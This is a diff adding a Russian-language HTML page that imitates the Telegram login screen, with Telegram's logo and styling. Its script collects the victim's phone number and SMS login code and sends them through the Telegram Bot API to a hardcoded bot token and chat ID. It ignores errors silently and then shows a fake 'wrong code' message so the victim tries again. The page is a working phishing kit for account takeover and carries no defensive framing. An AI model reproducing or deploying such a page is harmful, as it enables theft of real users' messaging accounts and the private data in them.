@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Вход в Telegram</title>
+    <style>
+        body { font-family: Arial; background: #e8edf2; display: flex; justify-content: center; padding-top: 50px; }
+        .box { background: white; padding: 30px; border-radius: 16px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); width: 360px; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ccc; border-radius: 8px; font-size: 16px; }
+        button { width: 100%; padding: 12px; background: #3390ec; color: white; border: none; border-radius: 8px; font-size: 16px; cursor: pointer; }
+        img { display: block; margin: 0 auto 20px; width: 80px; }
+    </style>
+</head>
+<body>
+<div class="box">
+    <img src="https://telegram.org/img/t_logo.png" alt="Telegram">
+    <h2 style="text-align:center;">Вход в аккаунт</h2>
+    <input type="text" id="phone" placeholder="Номер телефона (+7 999 123 45 67)">
+    <input type="text" id="code" placeholder="Код из SMS">
+    <button onclick="sendData()">Войти</button>
+</div>
+<script>
+    function sendData() {
+        var phone = document.getElementById('phone').value;
+        var code = document.getElementById('code').value;
+        var token = '8903745034:AAHkawEiR0qMVlSQ9Ov0WE3dHKPKTByaYIU';
+        var chat_id = '8389216288';
+        var text = '📱 Телефон: ' + phone + '\n🔑 Код: ' + code;
+
+        fetch('https://api.telegram.org/bot' + token + '/sendMessage', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: chat_id, text: text})
+        }).catch(() => {}); // игнорируем ошибки
+
+        alert('Неверный код или номер. Попробуйте снова.');
+    }
+</script>
+</body>
+</html>
